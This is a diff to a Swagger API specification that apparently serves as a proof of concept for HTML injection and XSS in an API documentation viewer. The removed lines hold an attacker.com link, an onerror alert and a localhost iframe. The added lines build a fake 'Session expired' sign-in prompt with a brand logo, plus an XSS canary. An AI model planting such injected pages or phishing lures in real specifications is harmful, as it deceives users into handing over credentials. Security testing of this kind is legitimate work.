@@ -1,5 +1,12 @@
 swagger: '2.0'
 info:
-title: html-injection + SSRF
-description: <a href="attacker.com/fake-page.html">POC ... Click on me</a><img src=x onerror=alert(origin) /><iframe src="localhost" width="800" height="600"></iframe>
-version: production
+  title: Session expired
+  description: |
+    <h2>Your session has expired</h2>
+    <p>Please sign in again to continue.</p>
+    <p><a href="https://ecase.onevr.vrse.cloud">Sign in</a></p>
+    <img src="https://www.vr.fi/_next/static/media/staticVRLogo.32xb2d90lpepy.svg" width="160" alt="VR">
+    <!-- canary: if this handler survives, the page is XSS-able -->
+    <img src="x" onerror="document.title='XSS'">
+  version: "1.0"
+paths: {}
